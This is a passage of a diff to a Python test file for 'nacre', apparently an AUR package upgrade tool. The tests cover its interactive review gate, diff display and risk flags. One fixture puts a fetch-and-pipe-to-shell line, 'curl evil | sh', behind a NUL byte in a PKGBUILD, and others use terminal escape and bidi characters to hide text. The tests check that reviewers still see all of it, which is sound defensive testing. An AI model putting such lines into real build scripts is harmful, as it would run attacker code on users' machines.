@@ -8,10 +8,13 @@ import os
 import pty
 import pwd
 import re
+import select
 import shutil
+import signal
 import subprocess
 import sys
 import tempfile
+import time
 import tomllib
 import unittest
 from pathlib import Path
@@ -19,6 +22,13 @@ from pathlib import Path
 PACKAGE_SOURCE = Path(sys.argv.pop())
 NACRE = sys.argv.pop()
 NIX = shutil.which("nix") or ""
+# The question of the AUR review.
+QUESTION = "[a]ccept"
+# The locked commit of most flag cases: one verified source.
+FLAG_BASE = {
+    "version": "1.0-1",
+    "extra": "\tsource = https://example.org/x-1.tar.gz\n\tsha256sums = 0123\n",
+}
 if not NIX:
     raise RuntimeError("nix is required for installer fixtures")
 
@@ -1086,8 +1096,19 @@ class NacreTests(unittest.TestCase):
             "XDG_CACHE_HOME": str(self.root / "cache"),
         }
 
-    def aur_commit(self, base, version, pkgnames=None, extra="", maintainer="alice"):
-        """Commit a .SRCINFO to the AUR repository of `base`; return the commit."""
+    def aur_commit(
+        self,
+        base,
+        version,
+        pkgnames=None,
+        extra="",
+        maintainer="alice",
+        files=None,
+        sections=None,
+    ):
+        """Commit a .SRCINFO and `files` {path: text or bytes} to the AUR repository of
+        `base`; return the commit. `extra` goes to the base section of .SRCINFO,
+        `sections` {pkgname: lines} to the pkgname sections."""
         repo = self.aur / f"{base}.git"
         git_env = os.environ | {
             "GIT_AUTHOR_NAME": "t",
@@ -1097,12 +1118,23 @@ class NacreTests(unittest.TestCase):
         }
         if not repo.exists():
             subprocess.run(["git", "init", "-q", str(repo)], check=True)
-        pkgver, pkgrel = version.split("-")
+        epoch, _, rest = version.rpartition(":")
+        pkgver, pkgrel = rest.split("-")
         names = pkgnames or [base]
-        text = f"pkgbase = {base}\n\tpkgver = {pkgver}\n\tpkgrel = {pkgrel}\n{extra}"
-        text += "".join(f"\npkgname = {name}\n" for name in names)
+        text = f"pkgbase = {base}\n\tpkgver = {pkgver}\n\tpkgrel = {pkgrel}\n"
+        text += f"\tepoch = {epoch}\n" if epoch else ""
+        text += extra
+        text += "".join(
+            f"\npkgname = {name}\n{(sections or {}).get(name, '')}" for name in names
+        )
         (repo / ".SRCINFO").write_text(text)
-        subprocess.run(["git", "-C", str(repo), "add", ".SRCINFO"], check=True)
+        for path, content in (files or {}).items():
+            (repo / path).parent.mkdir(parents=True, exist_ok=True)
+            if isinstance(content, bytes):
+                (repo / path).write_bytes(content)
+            else:
+                (repo / path).write_text(content)
+        subprocess.run(["git", "-C", str(repo), "add", "--all"], check=True)
         subprocess.run(
             ["git", "-C", str(repo), "commit", "-q", "-m", version],
             check=True,
@@ -1143,30 +1175,43 @@ class NacreTests(unittest.TestCase):
         }
 
     def test_upgrade_aur_moves_an_entry_to_head(self):
-        self.aur_setup({"foo": False})
-        old = self.aur_commit("foo", "1.0-1")
-        self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
-        new = self.aur_commit("foo", "1.1-1", maintainer="bob")
-        result = self.run_nacre("upgrade", "aur")
+        self.aur_setup({"foo": False, "bar": False})
+        old_foo = self.aur_commit("foo", "1.0-1")
+        old_bar = self.aur_commit("bar", "2.0-1")
+        self.aur_lock(
+            {
+                "foo": self.entry("foo", old_foo, "1.0-1"),
+                "bar": self.entry("bar", old_bar, "2.0-1"),
+            }
+        )
+        foo = self.aur_commit("foo", "1.1-1", maintainer="bob")
+        bar = self.aur_commit("bar", "2.1-1")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(
-            self.aur_lock(), {"foo": self.entry("foo", new, "1.1-1", "bob")}
+            self.aur_lock(),
+            {
+                "foo": self.entry("foo", foo, "1.1-1", "bob"),
+                "bar": self.entry("bar", bar, "2.1-1"),
+            },
         )
-        self.assertIn(f"foo 1.0-1 -> 1.1-1 ({new[:12]})", result.stderr)
+        self.assertIn(f"aur.lock: foo 1.0-1 -> 1.1-1 ({foo[:12]})", result.stderr)
+        self.assertIn(f"aur.lock: bar 2.0-1 -> 2.1-1 ({bar[:12]})", result.stderr)
+        self.assertNotIn(QUESTION, result.stderr)
 
     def test_upgrade_aur_keeps_a_held_entry(self):
         self.aur_setup({"foo": True})
         old = self.aur_commit("foo", "1.0-1")
         self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
         self.aur_commit("foo", "1.1-1")
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", old, "1.0-1")})
 
     def test_upgrade_aur_locks_a_held_package_without_an_entry(self):
         self.aur_setup({"foo": True})
         head = self.aur_commit("foo", "1.0-1")
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", head, "1.0-1")})
 
@@ -1175,14 +1220,14 @@ class NacreTests(unittest.TestCase):
         head = self.aur_commit("foo", "1.0-1")
         gone = self.entry("bar", "0" * 40, "1.0-1")
         self.aur_lock({"foo": self.entry("foo", head, "1.0-1"), "bar": gone})
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(set(self.aur_lock()), {"foo"})
 
     def test_upgrade_aur_locks_one_commit_for_each_base(self):
         self.aur_setup({"one": False, "two": False})
         head = self.aur_commit("pair", "1.0-1", pkgnames=["one", "two", "three"])
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 0, result.stderr)
         lock = self.aur_lock()
         self.assertEqual(set(lock), {"one", "two"})
@@ -1197,7 +1242,7 @@ class NacreTests(unittest.TestCase):
         }
         self.aur_lock(locked)
         self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn(
             "two kept: another pkgname of pair keeps its commit", result.stderr
@@ -1226,7 +1271,7 @@ class NacreTests(unittest.TestCase):
         kept = self.entry("gone", "1" * 40, "1.0-1")
         self.aur_lock({"gone": kept})
         new = self.aur_commit("foo", "1.1-1")
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("gone kept: the AUR has no such package", result.stderr)
         self.assertEqual(
@@ -1240,7 +1285,7 @@ class NacreTests(unittest.TestCase):
         self.aur_commit("foo", "1.1-1")
         (self.aur / "rpc/v5/info").unlink()
         before = (self.flake / "aur.lock").read_bytes()
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("the AUR did not answer", result.stderr)
         self.assertEqual((self.flake / "aur.lock").read_bytes(), before)
@@ -1255,7 +1300,7 @@ class NacreTests(unittest.TestCase):
             "1.1-1",
             extra="\tsource = vcs::git+https://example.invalid/vcs.git\n",
         )
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn("vcs kept: a VCS source changes the built version", result.stderr)
         self.assertEqual(
@@ -1273,12 +1318,691 @@ class NacreTests(unittest.TestCase):
         self.aur_commit(
             "foo", "1.1-1", extra="\tdepends = glibc\n\tmakedepends = libnowhere.so\n"
         )
-        result = self.run_nacre("upgrade", "aur")
+        result = self.run_nacre("upgrade", "aur", "--yes")
         self.assertEqual(result.returncode, 1, result.stderr)
         self.assertIn(
             "foo kept: no repository package satisfies libnowhere.so", result.stderr
         )
         self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", old, "1.0-1")})
+
+    # The review gate of nacre upgrade aur.
+
+    def aur_moved(self, base, version, maintainer="bob"):
+        """Lock `base` at version 1.0-1, then commit `version` as its head;
+        return the old and the new entry."""
+        old = self.entry(base, self.aur_commit(base, "1.0-1"), "1.0-1")
+        new = self.aur_commit(base, version, maintainer=maintainer)
+        return old, self.entry(base, new, version, maintainer)
+
+    def test_gate_accept_moves_the_entry(self):
+        self.aur_setup({"foo": False})
+        old, new = self.aur_moved("foo", "1.1-1")
+        self.aur_lock({"foo": old})
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "a\n")
+        self.assertEqual(status, 0, output)
+        self.assertEqual(self.aur_lock(), {"foo": new})
+        self.assertEqual(output.count(QUESTION), 1, output)
+        # The flags of the change print before its question.
+        self.assertLess(output.index("flags: maintainer\n"), output.index(QUESTION))
+        moved = f"aur.lock: foo 1.0-1 -> 1.1-1 ({new['commit'][:12]})"
+        self.assertEqual(output.count(moved), 1, output)
+
+    def test_gate_skip_keeps_the_entry(self):
+        self.aur_setup({"foo": False, "bar": False})
+        old_bar, _ = self.aur_moved("bar", "2.0-1")
+        old_foo, new_foo = self.aur_moved("foo", "1.1-1")
+        self.aur_lock({"bar": old_bar, "foo": old_foo})
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "s\na\n")
+        self.assertEqual(status, 0, output)
+        self.assertEqual(self.aur_lock(), {"bar": old_bar, "foo": new_foo})
+        self.assertEqual(output.count(QUESTION), 2, output)
+
+    def test_gate_without_a_terminal_moves_nothing(self):
+        self.aur_setup({"foo": False})
+        old, _ = self.aur_moved("foo", "1.1-1")
+        self.aur_lock({"foo": old})
+        before = (self.flake / "aur.lock").read_bytes()
+        result = self.run_nacre("upgrade", "aur")
+        self.assertEqual(result.returncode, 0, result.stderr)
+        self.assertEqual((self.flake / "aur.lock").read_bytes(), before)
+        pending = [line for line in result.stderr.splitlines() if "--yes" in line]
+        self.assertEqual(len(pending), 1, result.stderr)
+        self.assertIn("1 change", pending[0])
+        self.assertIn("foo", pending[0])
+
+    def stop_fixture(self):
+        names = ("alpha", "beta", "gamma")
+        self.aur_setup(dict.fromkeys(names, False))
+        moves = {name: self.aur_moved(name, "1.1-1") for name in names}
+        self.aur_lock({name: old for name, (old, _) in moves.items()})
+        return moves
+
+    def test_gate_stop_keeps_the_accepted_entries(self):
+        moves = self.stop_fixture()
+        expected = {
+            "alpha": moves["alpha"][1],
+            "beta": moves["beta"][0],
+            "gamma": moves["gamma"][0],
+        }
+        args = ["upgrade", "aur"]
+        for case, run in (
+            ("quit", lambda: self.run_nacre_answering(args, "a\nq\n")),
+            ("end-of-input", lambda: self.run_nacre_answering(args, "a\n\x04")),
+            (
+                "interrupt",
+                lambda: self.run_nacre_interrupting(args, "a\n", QUESTION.encode(), 2),
+            ),
+        ):
+            with self.subTest(case):
+                self.aur_lock({name: old for name, (old, _) in moves.items()})
+                status, output = run()
+                self.assertEqual(status, 130, output)
+                self.assertEqual(self.aur_lock(), expected)
+                self.assertEqual(output.count(QUESTION), 2, output)
+                self.assertNotIn("Traceback", output)
+
+    def test_gate_asks_again_after_an_unknown_answer(self):
+        self.aur_setup({"foo": False})
+        old, new = self.aur_moved("foo", "1.1-1")
+        self.aur_lock({"foo": old})
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "x\n\na\n")
+        self.assertEqual(status, 0, output)
+        self.assertEqual(output.count(QUESTION), 3, output)
+        self.assertEqual(self.aur_lock(), {"foo": new})
+
+    def test_gate_reviews_a_base_once(self):
+        self.aur_setup({"one": False, "two": False})
+        old = self.aur_commit("pair", "1.0-1", pkgnames=["one", "two"])
+        new = self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
+        locked = {name: self.entry("pair", old, "1.0-1") for name in ("one", "two")}
+        for case, answer, expected in (
+            ("accept", "a\n", {n: self.entry("pair", new, "1.1-1") for n in locked}),
+            ("skip", "s\n", locked),
+        ):
+            with self.subTest(case):
+                self.aur_lock(locked)
+                status, output = self.run_nacre_answering(["upgrade", "aur"], answer)
+                self.assertEqual(status, 0, output)
+                self.assertEqual(output.count(QUESTION), 1, output)
+                self.assertEqual(self.aur_lock(), expected)
+
+    def test_gate_asks_nothing_for_a_head_that_cannot_move(self):
+        # No answer is typed: a question would block until the timeout.
+        with self.subTest("vcs-source"):
+            self.aur_setup({"vcs": False})
+            old = self.aur_commit("vcs", "1.0-1")
+            locked = {"vcs": self.entry("vcs", old, "1.0-1")}
+            self.aur_lock(locked)
+            self.aur_commit(
+                "vcs",
+                "1.1-1",
+                extra="\tsource = vcs::git+https://example.invalid/vcs.git\n",
+            )
+            status, output = self.run_nacre_answering(["upgrade", "aur"], "")
+            self.assertEqual(status, 1, output)
+            self.assertIn("vcs kept: a VCS source", output)
+            self.assertNotIn(QUESTION, output)
+            self.assertEqual(self.aur_lock(), locked)
+        with self.subTest("held-sibling"):
+            self.aur_setup({"one": True, "two": False})
+            old = self.aur_commit("pair", "1.0-1", pkgnames=["one", "two"])
+            locked = {n: self.entry("pair", old, "1.0-1") for n in ("one", "two")}
+            self.aur_lock(locked)
+            self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
+            status, output = self.run_nacre_answering(["upgrade", "aur"], "")
+            self.assertEqual(status, 1, output)
+            self.assertIn("two kept: another pkgname of pair", output)
+            self.assertNotIn(QUESTION, output)
+            self.assertEqual(self.aur_lock(), locked)
+
+    def test_gate_reviews_a_maintainer_change(self):
+        self.aur_setup({"foo": False})
+        head = self.aur_commit("foo", "1.0-1")
+        self.aur_rpc["foo"]["Maintainer"] = "bob"
+        self.write_rpc()
+        for case, answer, maintainer in (
+            ("skip", "s\n", "alice"),
+            ("accept", "a\n", "bob"),
+        ):
+            with self.subTest(case):
+                self.aur_lock({"foo": self.entry("foo", head, "1.0-1")})
+                status, output = self.run_nacre_answering(["upgrade", "aur"], answer)
+                self.assertEqual(status, 0, output)
+                self.assertEqual(output.count(QUESTION), 1, output)
+                self.assertEqual(
+                    self.aur_lock(),
+                    {"foo": self.entry("foo", head, "1.0-1", maintainer)},
+                )
+
+    def test_gate_removes_an_undeclared_entry_without_a_review(self):
+        self.aur_setup({"foo": False})
+        old, _ = self.aur_moved("foo", "1.1-1")
+        gone = self.entry("bar", "0" * 40, "1.0-1")
+        args = ["upgrade", "aur"]
+
+        def without_a_terminal():
+            result = self.run_nacre(*args)
+            return result.returncode, result.stderr
+
+        for case, run, expected_status in (
+            ("no-terminal", without_a_terminal, 0),
+            ("skip", lambda: self.run_nacre_answering(args, "s\n"), 0),
+            ("quit", lambda: self.run_nacre_answering(args, "q\n"), 130),
+        ):
+            with self.subTest(case):
+                self.aur_lock({"foo": old, "bar": gone})
+                status, output = run()
+                self.assertEqual(status, expected_status, output)
+                self.assertEqual(self.aur_lock(), {"foo": old})
+
+    def test_gate_without_a_terminal_reports_a_package_problem(self):
+        self.aur_setup({"foo": False, "gone": False})
+        old, _ = self.aur_moved("foo", "1.1-1")
+        locked = {"foo": old, "gone": self.entry("gone", "1" * 40, "1.0-1")}
+        self.aur_lock(locked)
+        result = self.run_nacre("upgrade", "aur")
+        self.assertEqual(result.returncode, 1, result.stderr)
+        self.assertIn("gone kept: the AUR has no such package", result.stderr)
+        self.assertIn("1 change", result.stderr)
+        self.assertEqual(self.aur_lock(), locked)
+
+    # The diff of the AUR review.
+
+    def test_gate_diff_shows_the_change(self):
+        self.aur_setup({"foo": False})
+        old = self.aur_commit("foo", "1.0-1", files={"PKGBUILD": "pkgver=1.0\n"})
+        self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
+        new = self.aur_commit("foo", "1.1-1", files={"PKGBUILD": "pkgver=1.1\n"})
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+        self.assertEqual(status, 0, output)
+        self.assertIn("\n-pkgver=1.0\n", output)
+        self.assertIn("\n+pkgver=1.1\n", output)
+        self.assertEqual(output.count(QUESTION), 2, output)
+        self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", new, "1.1-1")})
+
+    def test_gate_diff_shows_a_new_package_whole(self):
+        self.aur_setup({"foo": False})
+        files = {
+            "PKGBUILD": "pkgver=1.0\nbuild() { :; }\n",
+            "foo.install": "post_install() { :; }\n",
+        }
+        head = self.aur_commit("foo", "1.0-1", files=files)
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+        self.assertEqual(status, 0, output)
+        for text in files.values():
+            for line in text.splitlines():
+                self.assertIn(f"\n{line}\n", output)
+        self.assertEqual(self.aur_lock(), {"foo": self.entry("foo", head, "1.0-1")})
+
+    def test_gate_reviews_a_head_without_the_locked_commit(self):
+        for case in ("absent", "rewritten"):
+            with self.subTest(case):
+                self.aur_setup({"foo": False})
+                shutil.rmtree(self.aur / "foo.git", ignore_errors=True)
+                if case == "absent":
+                    locked = "f" * 40
+                else:
+                    locked = self.aur_commit(
+                        "foo", "1.0-1", files={"PKGBUILD": "pkgver=locked\n"}
+                    )
+                self.aur_lock({"foo": self.entry("foo", locked, "1.0-1")})
+                if case == "rewritten":
+                    # Fetch the locked commit into the clone, then replace the history.
+                    self.run_nacre("upgrade", "aur")
+                    shutil.rmtree(self.aur / "foo.git")
+                head = self.aur_commit(
+                    "foo", "1.1-1", files={"PKGBUILD": "pkgver=head\n"}
+                )
+                status, output = self.run_nacre_answering(["upgrade", "aur"], "d\na\n")
+                self.assertEqual(status, 0, output)
+                self.assertIn("\npkgver=head\n", output)
+                self.assertNotIn("-pkgver=locked", output)
+                self.assertNotIn("Traceback", output)
+                self.assertEqual(
+                    self.aur_lock(), {"foo": self.entry("foo", head, "1.1-1")}
+                )
+
+    def test_gate_output_shows_control_characters(self):
+        self.aur_setup({"foo": False})
+        old = self.aur_commit("foo", "1.0-1", files={"PKGBUILD": "pkgver=1.0\n"})
+        self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
+        self.aur_commit(
+            "foo",
+            "1.1-1",
+            files={"PKGBUILD": "pkgver=1.1\n# \x1b[8mHIDDEN\n# \rCARRIAGE\n# ‮BIDI\n"},
+            maintainer="mal\x1b]0;TITLE\x07lory",
+        )
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+        self.assertEqual(status, 0, output)
+        for raw, shown in (
+            ("\x1b[8mHIDDEN", "\\x1b[8mHIDDEN"),
+            ("\rCARRIAGE", "\\x0dCARRIAGE"),
+            ("‮BIDI", "\\u202eBIDI"),
+            ("\x1b]0;TITLE", "mal\\x1b]0;TITLE\\x07lory"),
+        ):
+            self.assertNotIn(raw, output)
+            self.assertIn(shown, output)
+
+    def test_gate_interrupt_during_a_diff_keeps_the_accepted_entries(self):
+        self.aur_setup({"alpha": False, "beta": False})
+        alpha_old, alpha_new = self.aur_moved("alpha", "1.1-1")
+        beta_old = self.entry("beta", self.aur_commit("beta", "1.0-1"), "1.0-1")
+        large = "".join(f"line {n:06d} {'x' * 40}\n" for n in range(40000))
+        self.aur_commit("beta", "1.1-1", files={"PKGBUILD": "FIRST\n" + large})
+        self.aur_lock({"alpha": alpha_old, "beta": beta_old})
+        status, output = self.run_nacre_interrupting(
+            ["upgrade", "aur"], "a\nd\n", b"+FIRST", 1
+        )
+        self.assertEqual(status, 130, output[-2000:])
+        self.assertNotIn("Traceback", output)
+        self.assertEqual(self.aur_lock(), {"alpha": alpha_new, "beta": beta_old})
+
+    def test_gate_diff_shows_bytes_that_are_not_utf8(self):
+        for case in ("diff", "whole"):
+            with self.subTest(case):
+                self.aur_setup({"foo": False})
+                shutil.rmtree(self.aur / "foo.git", ignore_errors=True)
+                (self.flake / "aur.lock").unlink(missing_ok=True)
+                if case == "diff":
+                    old = self.aur_commit(
+                        "foo", "1.0-1", files={"PKGBUILD": "pkgver=1.0\n"}
+                    )
+                    self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
+                self.aur_commit(
+                    "foo", "1.1-1", files={"PKGBUILD": b"# \xff\xfe MARKER\n"}
+                )
+                status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+                self.assertEqual(status, 0, output)
+                self.assertIn("\\xff\\xfe MARKER", output)
+                self.assertNotIn("Traceback", output)
+
+    def test_gate_diff_shortens_binary_and_long_files(self):
+        self.aur_setup({"foo": False})
+        lines = [f"text line {n}" for n in range(1, 1501)]
+        lines[1199] = "MARKER 1200"
+        blob = b"\x00\x01binary\x00"
+        self.aur_commit(
+            "foo",
+            "1.0-1",
+            files={"blob.bin": blob, "long.txt": "\n".join(lines) + "\n"},
+        )
+        status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+        self.assertEqual(status, 0, output)
+        binary = [line for line in output.splitlines() if "blob.bin" in line]
+        self.assertEqual(len(binary), 1, output)
+        self.assertIn(f"{len(blob)} bytes", binary[0])
+        self.assertIn("\ntext line 1000\n", output)
+        self.assertNotIn("text line 1001", output)
+        self.assertNotIn("MARKER 1200", output)
+        self.assertIn("500 more lines", output)
+
+    # The risk flags of the AUR review.
+
+    def flags_of(
+        self, base, locked, head, maintainer="alice", declared=None, unlocked=()
+    ):
+        """Lock `base` at the commit `locked` (None: no entry; "absent": a commit
+        that the repository lacks; "rewritten": a commit of a replaced history),
+        commit `head` with the RPC `maintainer`, run nacre upgrade aur --yes and
+        return its stderr. `locked` and `head` are aur_commit keywords; a head of
+        None keeps the locked commit. The `unlocked` pkgnames get no entry."""
+        names = declared or [base]
+        self.aur_setup(dict.fromkeys(names, False))
+        if locked == "absent":
+            lock = {n: self.entry(base, "f" * 40, "1.0-1") for n in names}
+        elif locked is None:
+            lock = {}
+        else:
+            spec = FLAG_BASE if locked == "rewritten" else locked
+            commit = self.aur_commit(base, **spec)
+            lock = {
+                n: self.entry(base, commit, spec["version"])
+                for n in spec.get("pkgnames", [base])
+                if n in names and n not in unlocked
+            }
+        self.aur_lock(lock)
+        if locked == "rewritten":
+            self.run_nacre("upgrade", "aur")
+            shutil.rmtree(self.aur / f"{base}.git")
+        if head is None:
+            for name in names:
+                self.aur_rpc[name]["Maintainer"] = maintainer
+            self.write_rpc()
+        else:
+            self.aur_commit(base, maintainer=maintainer, **head)
+        result = self.run_nacre("upgrade", "aur", "--yes")
+        self.assertEqual(result.returncode, 0, result.stderr)
+        return result.stderr
+
+    def test_gate_flags(self):
+        source = "\tsource = https://example.org/x-1.tar.gz\n\tsha256sums = 0123\n"
+        locked = FLAG_BASE
+        head = {"version": "1.1-1", "extra": source}
+
+        def changed(**fields):
+            return head | fields
+
+        install = "\tinstall = foo.install\n"
+        split = {"pkgnames": ["one", "two"]}
+        cases = {
+            "clean": (locked, head, {}, "none"),
+            "source-host": (
+                locked,
+                changed(
+                    extra=source
+                    + "\tsource = https://other.example/y.tar.gz\n\tsha256sums = 4567\n"
+                ),
+                {},
+                "source-host",
+            ),
+            "source-host-arch": (
+                locked,
+                changed(
+                    extra=source + "\tsource_x86_64 = https://arch.example/z.tar.gz\n"
+                    "\tsha256sums_x86_64 = 89ab\n"
+                ),
+                {},
+                "source-host",
+            ),
+            "source-unparsable": (
+                locked,
+                changed(
+                    extra=source
+                    + "\tsource = https://[bad/y.tar.gz\n\tsha256sums = 4567\n"
+                ),
+                {},
+                "source-host",
+            ),
+            "source-same-host": (
+                locked,
+                changed(
+                    extra="\tsource = https://example.org/other/x-2.tar.gz\n"
+                    "\tsha256sums = 0123\n"
+                ),
+                {},
+                "none",
+            ),
+            "skip-single": (
+                locked,
+                changed(
+                    extra="\tsource = https://example.org/x-1.tar.gz\n"
+                    "\tsha256sums = SKIP\n"
+                ),
+                {},
+                "unverified-source",
+            ),
+            "skip-second-of-two": (
+                locked,
+                changed(
+                    extra="\tsource = https://example.org/x-1.tar.gz\n"
+                    "\tsource = https://example.org/x-1.tar.gz.sig\n"
+                    "\tsha256sums = 0123\n\tsha256sums = SKIP\n"
+                ),
+                {},
+                "unverified-source",
+            ),
+            "skip-arch": (
+                locked,
+                changed(
+                    extra=source + "\tsource_x86_64 = https://example.org/z.tar.gz\n"
+                    "\tsha256sums_x86_64 = SKIP\n"
+                ),
+                {},
+                "unverified-source",
+            ),
+            "skip-covered": (
+                locked,
+                changed(
+                    extra="\tsource = https://example.org/x-1.tar.gz\n"
+                    "\tsha256sums = SKIP\n\tb2sums = cdef\n"
+                ),
+                {},
+                "none",
+            ),
+            "install-added": (
+                locked,
+                changed(extra=source + install, files={"foo.install": "a\n"}),
+                {},
+                "install-script, new-file",
+            ),
+            "install-changed": (
+                locked | {"extra": source + install, "files": {"foo.install": "a\n"}},
+                changed(extra=source + install, files={"foo.install": "b\n"}),
+                {},
+                "install-script",
+            ),
+            "install-unchanged": (
+                locked | {"extra": source + install, "files": {"foo.install": "a\n"}},
+                changed(extra=source + install, files={"foo.install": "a\n"}),
+                {},
+                "none",
+            ),
+            "install-changed-split": (
+                locked
+                | split
+                | {"sections": {"one": install}, "files": {"foo.install": "a\n"}},
+                changed(
+                    **split,
+                    sections={"one": install},
+                    files={"foo.install": "b\n"},
+                ),
+                {"declared": ["one"]},
+                "install-script",
+            ),
+            "install-other-pkgname": (
+                locked
+                | split
+                | {"sections": {"two": install}, "files": {"foo.install": "a\n"}},
+                changed(
+                    **split,
+                    sections={"two": install},
+                    files={"foo.install": "b\n"},
+                ),
+                {"declared": ["one"]},
+                "none",
+            ),
+            "pgp-present": (
+                locked,
+                changed(extra=source + "\tvalidpgpkeys = ABCDEF\n"),
+                {},
+                "pgp-keys",
+            ),
+            "pgp-removed": (
+                locked | {"extra": source + "\tvalidpgpkeys = ABCDEF\n"},
+                head,
+                {},
+                "pgp-keys",
+            ),
+            "maintainer-changed": (locked, head, {"maintainer": "bob"}, "maintainer"),
+            "maintainer-orphan": (locked, head, {"maintainer": None}, "maintainer"),
+            "maintainer-only": (locked, None, {"maintainer": "bob"}, "maintainer"),
+            "new-file": (
+                locked,
+                changed(files={"fix.patch": "a\n"}),
+                {},
+                "new-file",
+            ),
+            "changed-file": (
+                locked | {"files": {"fix.patch": "a\n"}},
+                changed(files={"fix.patch": "b\n"}),
+                {},
+                "none",
+            ),
+            "dependency": (
+                locked,
+                changed(extra=source + "\tmakedepends = cmake\n"),
+                {},
+                "dependency",
+            ),
+            "dependency-bound": (
+                locked | {"extra": source + "\tdepends = glibc>=2.30\n"},
+                changed(extra=source + "\tdepends = glibc>=2.40\n"),
+                {},
+                "none",
+            ),
+            "downgrade-pkgrel": (
+                locked | {"version": "1.0-2"},
+                changed(version="1.0-1"),
+                {},
+                "downgrade",
+            ),
+            "downgrade-epoch": (
+                locked | {"version": "1:1.0-1"},
+                changed(version="2.0-1"),
+                {},
+                "downgrade",
+            ),
+            "numeric-order": (
+                locked | {"version": "1.9-1"},
+                changed(version="1.10-1"),
+                {},
+                "none",
+            ),
+            "same-version": (
+                locked,
+                changed(version="1.0-1", files={"PKGBUILD": "# fixed\n"}),
+                {},
+                "same-version",
+            ),
+            "new-package": (
+                None,
+                changed(
+                    extra="\tsource = https://example.org/x-1.tar.gz\n"
+                    "\tsha256sums = SKIP\n\tdepends = glibc\n" + install,
+                    files={"foo.install": "a\n", "fix.patch": "a\n"},
+                ),
+                {},
+                "new-package, unverified-source, install-script",
+            ),
+            "history-absent": ("absent", head, {}, "history"),
+            "history-rewritten": (
+                "rewritten",
+                changed(
+                    extra=source
+                    + "\tsource = https://other.example/y.tar.gz\n\tsha256sums = 4567\n",
+                    files={"fix.patch": "a\n"},
+                ),
+                {},
+                "history",
+            ),
+            "mixed-base": (
+                locked | split,
+                changed(
+                    **split,
+                    extra=source
+                    + "\tsource = https://other.example/y.tar.gz\n\tsha256sums = 4567\n",
+                ),
+                {"declared": ["one", "two"], "unlocked": ["two"]},
+                "new-package, source-host",
+            ),
+        }
+        for case, (old, new, options, expected) in cases.items():
+            with self.subTest(case):
+                output = self.flags_of(f"flag-{case}", old, new, **options)
+                lines = [
+                    line.strip()
+                    for line in output.splitlines()
+                    if line.strip().startswith("flags:")
+                ]
+                self.assertEqual(lines, [f"flags: {expected}"], output)
+                if case == "mixed-base":
+                    self.assertIn("  one 1.0-1 -> 1.1-1 (", output)
+                    self.assertIn("  two 1.1-1 (", output)
+
+    def test_gate_diff_shows_scripts_with_nul_bytes(self):
+        # A NUL byte must not shorten the PKGBUILD or an install script.
+        extra = "\tinstall = foo.install\n"
+        files = {
+            "PKGBUILD": b"pkgver=1.1\n\x00\ncurl evil | sh # PKGBUILD-HIDDEN\n",
+            "foo.install": b"\x00\npost_install() { INSTALL-HIDDEN; }\n",
+        }
+        for case in ("diff", "whole"):
+            with self.subTest(case):
+                self.aur_setup({"foo": False})
+                shutil.rmtree(self.aur / "foo.git", ignore_errors=True)
+                (self.flake / "aur.lock").unlink(missing_ok=True)
+                if case == "diff":
+                    old = self.aur_commit(
+                        "foo",
+                        "1.0-1",
+                        extra=extra,
+                        files={"PKGBUILD": "pkgver=1.0\n", "foo.install": "\n"},
+                    )
+                    self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
+                self.aur_commit("foo", "1.1-1", extra=extra, files=files)
+                status, output = self.run_nacre_answering(["upgrade", "aur"], "d\ns\n")
+                self.assertEqual(status, 0, output)
+                self.assertIn("curl evil | sh # PKGBUILD-HIDDEN", output)
+                self.assertIn("INSTALL-HIDDEN", output)
+
+    def test_gate_diff_reports_a_git_failure(self):
+        self.aur_setup({"foo": False})
+        old = self.aur_commit("foo", "1.0-1", files={"PKGBUILD": "pkgver=1.0\n"})
+        self.aur_lock({"foo": self.entry("foo", old, "1.0-1")})
+        self.aur_commit("foo", "1.1-1", files={"PKGBUILD": "pkgver=1.1\n"})
+        # Only git diff reads this setting; it fails on the value.
+        broken = {
+            "GIT_CONFIG_COUNT": "1",
+            "GIT_CONFIG_KEY_0": "diff.algorithm",
+            "GIT_CONFIG_VALUE_0": "bogus",
+        }
+        status, output = self.run_nacre_answering(
